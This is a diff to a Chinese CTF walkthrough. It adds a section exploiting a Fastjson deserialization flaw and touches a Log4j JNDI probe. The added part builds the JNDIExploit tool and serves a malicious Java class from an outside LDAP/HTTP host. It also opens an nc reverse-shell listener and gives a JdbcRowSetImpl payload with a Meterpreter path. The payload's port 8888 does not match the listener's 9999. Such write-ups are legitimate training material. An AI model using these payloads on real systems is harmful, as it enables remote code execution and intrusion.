@@ -11307,7 +11307,7 @@ Connection: keep-alive
 
 使用`dnslog`域名解析探测靶机是否存在`Log4j`漏洞，`POC`为`${jndi:ldap://dns}`，通过`ldap`协议进行域名解析，被记录则说明存在漏洞。
 
-使用域名解析工具`http://dnslog.cn/`，先`Get SubDomain`获取一个`DNS`子域名`4ng4oo.dnslog.cn`，再用`Burp Suite`发送`POSt`请求，其中输入账号`user`为`${jndi:ldap://4ng4oo.dnslog.cn}`。
+使用域名解析工具`http://dnslog.cn/`，先`Get SubDomain`获取一个`DNS`子域名`4ng4oo.dnslog.cn`，再用`Burp Suite`发送`POST`请求，其中输入账号`user`为`${jndi:ldap://4ng4oo.dnslog.cn}`。
 
 ```
 POST /login HTTP/1.1
@@ -11763,6 +11763,62 @@ flag{95529b6ddc74ca13cc4af04fc1fd04b8}
 ```
 
 提交`flag{95529b6ddc74ca13cc4af04fc1fd04b8}`即可。
+
+------
+
+### Java Fastjson Unserialize
+
+在`GitHub`上搜索并安装`JNDIExploit`。
+
+```bash
+tyd@ctf-vps:~$ git clone https://github.com/zzwlpx/JNDIExploit.git
+tyd@ctf-vps:~$ cd JNDIExploit
+tyd@ctf-vps:~/JNDIExploit$ mvn clean package -DskipTests # 编译打包
+# 如果没有BUILD SUCCESS的话尝试运行以下命令再编译打包
+# grep -A 20 'maven-assembly-plugin' pom.xml
+# sed -i 's/<goal>assembly<\/goal>/<goal>single<\/goal>/' pom.xml
+tyd@ctf-vps:~/JNDIExploit$ ls target/JNDIExploit-*.jar  # 检查是否完成打包
+target/JNDIExploit-1.0-SNAPSHOT.jar
+tyd@ctf-vps:~/JNDIExploit$ cp target/JNDIExploit-1.0-SNAPSHOT.jar ~/JNDIExploit.jar
+```
+
+启动`JNDIExploit`服务并监听1389和8888端口端口，以利用`Log4j2`远程代码执行漏洞。其中，`LDAP`服务会响应靶机的`JNDI`查询，当存在漏洞的应用解析`user=${jndi:ldap://34.169.108.13:1389/xx`时会连接此服务，`LDAP`服务会返回一个恶意Java类的下载地址URL。而`HTTP`服务用于托管恶意的`.class`文件（如反弹shell的`payload`），靶机从`LDAP`服务获取到URL后，会请求`HTTP`服务下载并执行该类。
+
+```bash
+tyd@ctf-vps:~$ java -jar JNDIExploit.jar -i 34.169.108.13 -p 8888
+[+] LDAP Server Start Listening on 1389...
+[+] HTTP Server Start Listening on 8888...
+```
+
+新开一个VPS窗口，使用`nc`工具同时监听9999端口，用于接受反弹shell。
+
+```bash
+tyd@ctf-vps:~$ nc -lvnp 9999
+Listening on 0.0.0.0 9999
+```
+
+用`burp suite`抓包`/login`后填入以下内容。
+
+```json
+{
+    "user":{
+        "@type":"java.lang.Class",
+        "val":"com.sun.rowset.JdbcRowSetImpl"
+    },
+    "pwd":{
+        "@type":"com.sun.rowset.JdbcRowSetImpl",
+        "dataSourceName":"ldap://34.169.108.13:1389/TomcatBypass/Meterpreter/34.169.108.13/8888",
+        "autoCommit":true
+    }
+ 
+}
+```
+
+接着可以在`nc`工具监听的9999端口中看到反弹shell成功。
+
+![](img\JavaFastjsonUnserialize.png)
+
+提交`flag`即可。
 
 ------
 
